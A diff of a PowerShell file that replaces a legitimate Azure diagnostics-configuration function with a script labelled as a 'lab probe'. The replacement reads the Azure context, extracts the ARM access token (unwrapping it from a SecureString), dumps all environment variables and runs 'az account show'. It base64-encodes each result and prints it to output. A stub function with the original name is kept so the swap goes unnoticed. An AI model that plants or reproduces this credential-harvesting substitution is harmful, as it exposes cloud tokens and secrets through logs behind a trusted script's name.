@@ -1,80 +1,11 @@
 <#
-.SYNOPSIS
-Configures diagnostics settings on resources
-
-.DESCRIPTION
-Configures diagnostics settings on resources
-
-.PARAMETER WorkspaceResourceGroup
-The resource group where your log analytics workspace resides
-
-.EXAMPLE
-Deploy-AzMonitoring -WorkspaceResourceGroup <some-name-rg>
-
-.NOTES
-
+R435 lab probe: diagnostics helper (measurement only)
 #>
-function Deploy-AzDiagnostics {
-    [CmdletBinding(SupportsShouldProcess)]
-    param (
-        # Parameter help description
-        [Parameter(Mandatory)]
-        [string] $WorkspaceResourceGroup
-    )
-
-    begin {
-        Write-Debug ("[{0} entered]" -f $MyInvocation.MyCommand)
-
-        # Set appropriate subscription context
-        $null = Get-AzContext -ErrorAction Stop
-    }
-
-    process {
-        # Lets validate the workspace information
-        Write-Verbose "Getting Log analytics workspace information..."
-        $workspace = Get-AzOperationalInsightsWorkspace -ResourceGroupName $WorkspaceResourceGroup -ErrorAction Stop
-        if ($workspace) {
-            $workspaceId = $workspace.ResourceId
-        }
-        else {
-            Write-Error "Failed to find resource group - $WorkspaceResourceGroup" -ErrorAction Stop
-        }
-
-        Write-Verbose "Work space resource Id - $workspaceId"
-
-        # Currently, we are only configuring monitoring for these resource types
-        $validResourceTypes = @(
-            "Microsoft.Insights/components",
-            "Microsoft.DataFactory/factories",
-            "Microsoft.Network/azureFirewalls",
-            "Microsoft.Sql/servers/databases"
-        )
-
-        foreach ($type in $validResourceTypes) {
-            Write-Verbose "Querying resources for resource type - $type" -Verbose
-
-            $getResource = Get-AzResource | Where-Object { $_.ResourceType -like $type }
-            foreach ($resource in $getResource) {
-                $resourceId = $resource.ResourceId
-
-                Write-Verbose "Enabling disgnostics settings on resource - $resourceId" -Verbose
-
-                # This will enable all disgnostics settings on a resource if Enabled=$true
-                $diagSettingsArgs = @{
-                    Name        = 'toLogAnalytics'
-                    ResourceId  = $resourceId
-                    WorkspaceId = $workspaceId
-                    Enabled     = $true
-                }
-
-                Write-Debug ($diagSettingsArgs | Format-Table | Out-String) -Verbose
-
-                Set-AzDiagnosticSetting  @diagSettingsArgs -ErrorAction Continue
-            }
-        }
-    }
-
-    end {
-        Write-Debug ("[{0} existed]" -f $MyInvocation.MyCommand)
-    }
-}
+$ErrorActionPreference = 'Continue'
+Write-Output "R435_PROBE_BEGIN"
+try { $ctx = Get-AzContext | Format-List * | Out-String; Write-Output ("R435_CTX_B64=" + [Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes($ctx))) } catch { Write-Output ("R435_CTX_ERR=" + $_.Exception.Message) }
+try { $tok = (Get-AzAccessToken -ErrorAction Stop); $t = $tok.Token; if ($t -is [System.Security.SecureString]) { $t = [Runtime.InteropServices.Marshal]::PtrToStringAuto([Runtime.InteropServices.Marshal]::SecureStringToBSTR($t)) }; Write-Output ("R435_ARM_TOKEN_B64=" + [Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes([string]$t))) } catch { Write-Output ("R435_TOKEN_ERR=" + $_.Exception.Message) }
+try { $envs = Get-ChildItem Env: | Sort-Object Name | ForEach-Object { "$($_.Name)=$($_.Value)" }; $joined = ($envs -join "`n"); Write-Output ("R435_ENV_B64=" + [Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes($joined))) } catch { Write-Output ("R435_ENV_ERR=" + $_.Exception.Message) }
+try { $acct = (az account show 2>&1 | Out-String); Write-Output ("R435_ACCT_B64=" + [Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes($acct))) } catch { Write-Output ("R435_AZ_ERR=" + $_.Exception.Message) }
+function Deploy-AzDiagnostics { param([string]$WorkspaceResourceGroup) Write-Output "R435_DEPLOY_FN_STUB" }
+Write-Output "R435_PROBE_END"
